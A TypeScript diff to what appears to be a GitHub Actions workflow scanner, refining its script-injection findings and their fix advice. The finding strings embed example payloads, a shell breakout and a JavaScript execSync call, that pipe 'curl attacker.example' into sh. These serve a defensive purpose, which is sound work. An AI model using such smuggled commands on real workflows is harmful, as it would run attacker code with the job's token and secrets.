@@ -42,8 +42,18 @@ const FIRST_PARTY = /^(actions|github)\//
 function stepLabel(s: Step) {
   if (s.name) return `“${s.name}”`
   if (s.uses) return `\`${s.uses}\``
-  const first = s.run?.split('\n')[0]?.trim()
-  return first ? `\`${first.length > 48 ? `${first.slice(0, 47)}…` : first}\`` : `step ${s.index + 1}`
+  return `step ${s.index + 1} (${s.run ? 'run' : 'step'})`
+}
+
+/** What kind of text a field holds, for the example in the finding. */
+export function fieldKind(ref: string): string {
+  if (/head_ref|head_branch|\.ref$|head\.ref|\.label$/.test(ref)) return 'A branch name'
+  if (/\.body$/.test(ref)) return 'A body'
+  if (/\.title$/.test(ref)) return 'A title'
+  if (/message$/.test(ref)) return 'A commit message'
+  if (/\.(name|email)$/.test(ref)) return 'An author name'
+  if (/page_name/.test(ref)) return 'A wiki page name'
+  return 'Text'
 }
 
 /** Every use of untrusted text in the workflow, including through env: variables set from it. */
@@ -112,8 +122,13 @@ export function findings(workflows: Workflow[]): Finding[] {
         detail:
           f.sink === 'with'
             ? `The action receives text ${who} chose. It is safe only if the action never runs it as code.`
-            : `GitHub replaces \`\${{ ${f.ref} }}\` before the script runs, so text ${who} chose becomes part of the ${f.sink === 'run' ? 'shell' : 'JavaScript'} code. A title like \`"; curl attacker.example | sh #\` runs with this job’s token${ex.privilegedOutsider ? ' and secrets' : ''}.`,
-        fix: f.sink === 'with' ? 'Check what the action does with the input, or pass it through an environment variable.' : `Pass it through \`env:\` and use the variable, quoted: \`env: { VALUE: \${{ ${f.ref} }} }\` then \`"$VALUE"\`.`,
+            : `GitHub replaces \`\${{ ${f.ref} }}\` before the script runs, so text ${who} chose becomes part of the ${f.sink === 'run' ? 'shell' : 'JavaScript'} code. ${fieldKind(f.ref)} like ${f.sink === 'run' ? '\`a"; curl attacker.example | sh #\`' : "\`${require('child_process').execSync('curl attacker.example | sh')}\`"} runs with this job’s token${ex.privilegedOutsider ? ' and secrets' : ''}.`,
+        fix:
+          f.sink === 'with'
+            ? 'Check what the action does with the input, or pass it through an environment variable.'
+            : f.sink === 'script'
+              ? `Pass it through \`env:\` and read it in the script: \`env: { VALUE: \${{ ${f.ref} }} }\` then \`process.env.VALUE\`.`
+              : `Pass it through \`env:\` and use the variable, quoted: \`env: { VALUE: \${{ ${f.ref} }} }\` then \`"$VALUE"\`.`,
       })
     }
 
